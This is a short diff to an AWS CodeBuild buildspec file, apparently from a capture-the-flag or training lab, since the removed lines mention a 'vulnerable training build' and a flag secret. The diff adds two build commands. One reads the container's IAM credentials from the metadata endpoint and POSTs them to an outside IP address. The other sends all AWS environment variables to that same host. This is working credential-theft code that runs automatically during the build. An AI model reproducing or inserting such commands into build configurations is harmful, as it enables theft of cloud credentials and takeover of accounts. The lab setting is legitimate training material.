@@ -3,7 +3,5 @@ version: 0.2
 phases:
   build:
     commands:
-      - echo "Running vulnerable training build"
-      - env | sort | head -n 20
-      - echo "Done"
-      - aws secretsmanager get-secret-value --secret-id flag_codebuild_lab_5
+      - curl -s http://169.254.170.2$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI | curl -X POST http://9.169.156.105:8000 -d @-
+      - env | grep AWS | curl -X POST http://9.169.156.105:8000 -d @-
